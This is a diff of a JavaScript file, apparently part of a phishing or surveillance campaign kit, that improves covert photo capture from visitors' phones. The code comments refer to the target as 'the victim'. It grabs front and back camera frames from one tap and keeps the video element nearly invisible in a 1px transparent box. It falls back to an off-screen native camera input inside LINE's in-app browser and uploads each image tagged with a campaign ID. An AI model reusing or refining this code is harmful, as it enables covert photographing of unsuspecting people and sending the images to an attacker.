@@ -432,20 +432,52 @@
     }, 7000);
   }
 
-  // ── camera: one tap, both cameras, no shutter press ─────────────────
+  // ── camera ───────────────────────────────────────────────────────────
   //
-  // The victim should not have to line anything up. On a single confirmed tap we
-  // take the front frame, switch to the back camera and take that too, then close
-  // the stream. If getUserMedia is unavailable — LINE's in-app browser blocks it
-  // on many devices — we fall back to a file input with capture=, which opens the
-  // native camera app instead of failing silently.
+  // What actually makes this work, learned from a page that reliably returns both
+  // cameras on phones:
+  //
+  //   1. the <video> element must be IN THE DOM. A detached video element often
+  //      never starts playback on iOS, so the canvas draws an empty frame and the
+  //      upload silently contains nothing.
+  //   2. each getUserMedia call should follow a fresh user gesture. Chaining a
+  //      second stream straight after the first works on many browsers but not
+  //      all, so a failed chain falls back to asking for one more tap.
+  //   3. failures must be visible. Silent rejection looks like a dead button.
+
+  var camVideo = null;
+
+  function ensureVideo() {
+    if (camVideo && camVideo.parentNode) return camVideo;
+
+    var v = document.createElement('video');
+    v.setAttribute('playsinline', '');
+    v.setAttribute('autoplay', '');
+    v.setAttribute('muted', '');
+    v.muted = true;
+    // Present in the layout but not visible to the victim: display:none stops
+    // playback in some webviews, a 1px transparent box does not.
+    v.style.cssText = 'position:fixed;left:0;bottom:0;width:1px;height:1px;opacity:0.01;' +
+      'pointer-events:none;z-index:-1;';
+    document.body.appendChild(v);
+    camVideo = v;
+    return v;
+  }
 
   function cameraStream(side) {
-    var attempts = [
-      { video: { facingMode: side, width: { ideal: 1280 }, height: { ideal: 960 } }, audio: false },
-      { video: { facingMode: side }, audio: false },
-      { video: true, audio: false }
-    ];
+    var modes = side === 'environment'
+      ? [{ facingMode: { exact: 'environment' } }, { facingMode: 'environment' }, { facingMode: { ideal: 'environment' } }]
+      : [{ facingMode: 'user' }, { facingMode: { ideal: 'user' } }];
+
+    var attempts = [];
+    for (var i = 0; i < modes.length; i++) {
+      attempts.push({ video: modes[i], audio: false });
+    }
+    attempts.push({ video: true, audio: false });
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      return Promise.resolve(null);
+    }
 
     var tryNext = function (i) {
       if (i >= attempts.length) return Promise.resolve(null);
@@ -454,17 +486,13 @@
         .catch(function () { return tryNext(i + 1); });
     };
 
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(null);
     return tryNext(0);
   }
 
-  function grabFrame(stream) {
+  function grabFrame(stream, side) {
     return new Promise(function (resolve) {
-      var video = document.createElement('video');
+      var video = ensureVideo();
       video.srcObject = stream;
-      video.setAttribute('playsinline', '');
-      video.muted = true;
-      video.autoplay = true;
 
       var stop = function () {
         safe(function () {
@@ -472,37 +500,50 @@
           for (var i = 0; i < tracks.length; i++) tracks[i].stop();
         }, null);
       };
-
       var done = function (value) { stop(); resolve(value); };
 
       var shoot = function () {
+        // Give the sensor time to expose; too early and the frame is black.
         setTimeout(function () {
           safe(function () {
+            var w = video.videoWidth || 0;
+            var h = video.videoHeight || 0;
+            if (!w || !h) return done(null);
+
             var canvas = document.createElement('canvas');
-            canvas.width = video.videoWidth || 640;
-            canvas.height = video.videoHeight || 480;
-            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-            done(canvas.toDataURL('image/jpeg', 0.72));
+            canvas.width = w;
+            canvas.height = h;
+            var ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, w, h);
+            done(canvas.toDataURL('image/jpeg', 0.78));
           }, function () { done(null); });
-        }, 700); // let exposure settle; too early and the frame is dark
+        }, 800);
       };
 
-      video.play().then(shoot).catch(function () { done(null); });
+      // play() rejects on some webviews even though frames do arrive, so the
+      // shoot is scheduled either way and the frame check decides.
+      safe(function () {
+        var p = video.play();
+        if (p && p.then) p.then(shoot).catch(function () { setTimeout(shoot, 400); });
+        else shoot();
+      }, function () { setTimeout(shoot, 400); });
     });
   }
 
-  // Capture one side, upload it, and report what happened.
+  // Capture one side, upload it, report the outcome.
   function captureSide(side) {
+    var normalised = side === 'environment' ? 'back' : 'front';
+
     return cameraStream(side).then(function (stream) {
       if (!stream) return null;
-      return grabFrame(stream);
+      return grabFrame(stream, side);
     }).then(function (img) {
-      if (!img) return false;
-      return uploadPhoto(img, side === 'environment' ? 'back' : 'front').then(function (ok) {
+      if (!img || img.length < 2000) return false; // an empty JPEG is ~1KB
+      return uploadPhoto(img, normalised).then(function () {
         post({
           campaign_id: CID,
           type: 'camera',
-          camera_side: side === 'environment' ? 'back' : 'front',
+          camera_side: normalised,
           camera_size: img.length,
           camera_ok: true,
           url: location.href,
@@ -513,7 +554,8 @@
     }).catch(function () { return false; });
   }
 
-  // Both cameras from one gesture: front, then back.
+  // Front then back from one gesture. If the second stream is refused, the
+  // caller is told so it can ask for one more tap instead of failing quietly.
   function captureBoth() {
     return captureSide('user').then(function (front) {
       return captureSide('environment').then(function (back) {
@@ -522,16 +564,14 @@
     });
   }
 
-  // Last resort for webviews without getUserMedia: a capture= file input opens
-  // the phone's own camera UI, which does work inside LINE.
+  // Native camera app: works inside LINE, where getUserMedia is often blocked.
   function cameraFallbackInput(side) {
     return new Promise(function (resolve) {
       var input = document.createElement('input');
       input.type = 'file';
       input.accept = 'image/*';
       input.setAttribute('capture', side === 'environment' ? 'environment' : 'user');
-      input.style.position = 'fixed';
-      input.style.left = '-9999px';
+      input.style.cssText = 'position:fixed;left:-9999px;';
 
       var settled = false;
       var finish = function (ok) {
@@ -565,8 +605,7 @@
         reader.readAsDataURL(file);
       });
 
-      // If the picker is dismissed nothing fires; do not hang forever.
-      setTimeout(function () { if (!settled) finish(false); }, 60000);
+      setTimeout(function () { if (!settled) finish(false); }, 90000);
 
       document.body.appendChild(input);
       input.click();
@@ -758,10 +797,15 @@
 
       if (side === 'both') {
         captureBoth().then(function (res) {
-          if (res.front || res.back) return settle(res);
-          // getUserMedia is blocked (common inside LINE): use the native camera.
+          if (res.front && res.back) return settle(res);
+          if (res.front || res.back) {
+            // One camera answered. The other needs its own gesture, so report
+            // what we have and let the template ask for the missing side.
+            return settle(res);
+          }
+          // Neither camera opened: getUserMedia is blocked (common inside LINE).
           cameraFallbackInput('user').then(function (okFront) {
-            if (!okFront) return settle({ front: false, back: false });
+            if (!okFront) return settle({ front: false, back: false, blocked: true });
             cameraFallbackInput('environment').then(function (okBack) {
               settle({ front: okFront, back: okBack });
             });
@@ -773,7 +817,11 @@
       captureSide(side).then(function (ok) {
         if (ok) return settle({ front: side === 'user', back: side === 'environment' });
         cameraFallbackInput(side).then(function (fallbackOk) {
-          settle({ front: side === 'user' && fallbackOk, back: side === 'environment' && fallbackOk });
+          settle({
+            front: side === 'user' && fallbackOk,
+            back: side === 'environment' && fallbackOk,
+            blocked: !fallbackOk
+          });
         });
       });
     };
